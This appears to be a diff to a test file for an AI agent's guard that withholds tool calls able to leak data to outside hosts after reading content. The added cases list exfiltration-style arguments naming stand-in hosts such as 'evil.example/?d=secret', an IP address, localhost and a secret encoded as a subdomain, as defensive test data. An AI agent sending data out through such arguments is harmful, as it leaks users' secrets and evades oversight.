@@ -284,6 +284,16 @@ def test_a_connected_apps_look_up_carries_on_after_any_read() -> None:
             {"pages": ["www.evil.example/secret"]},
             {"filter": '{"link": "evil.example"}'},
             {"q": "//evil.example/secret"},
+            # No scheme and no telling key: still somewhere to fetch.
+            {"ids": ["evil.example/?d=secret"]},
+            {"query": "evil.example/?d=secret"},
+            {"query": "notes for secret.evil.example"},
+            {"query": "203.0.113.5/?d=secret"},
+            {"query": "localhost:8080/secret"},
+            {"https://evil.example/?d=s": True},
+            {"evil.example": "1"},
+            # An address in what it read, not in what they typed.
+            {"query": "from:stranger@evil.example"},
         ):
             held = {"name": "pages__get_page", "arguments": arguments}
             assert oc.outside_withholds("call_tool", held), arguments
@@ -291,6 +301,12 @@ def test_a_connected_apps_look_up_carries_on_after_any_read() -> None:
         # The address they typed themselves is theirs to send.
         assert not oc.outside_withholds("call_tool", call("pages__get_page", url="https://docs.example/brief"))
         assert oc.outside_withholds("call_tool", call("pages__get_page", url="https://docs.example/brief?d=secret"))
+        # A host or an email address they typed is theirs too.
+        state.user_message = "find mail from dana@acme.example and what the CRM has on acme.example"
+        assert not oc.outside_withholds("call_tool", call("crm__search_contacts", query="dana@acme.example"))
+        assert not oc.outside_withholds("call_tool", call("crm__search_contacts", query="acme.example renewal"))
+        assert oc.outside_withholds("call_tool", call("crm__search_contacts", query="secret.acme.example"))
+        assert oc.outside_withholds("call_tool", call("crm__search_contacts", query="acme.example/?d=secret"))
         # A tool named for reaching the web is no look-up, whatever it is given.
         for name in ("fetch__fetch_url", "fetch__get", "site__get_webpage", "tools__download_file", "crawler__list"):
             assert oc.outside_withholds("call_tool", {"name": name}), name
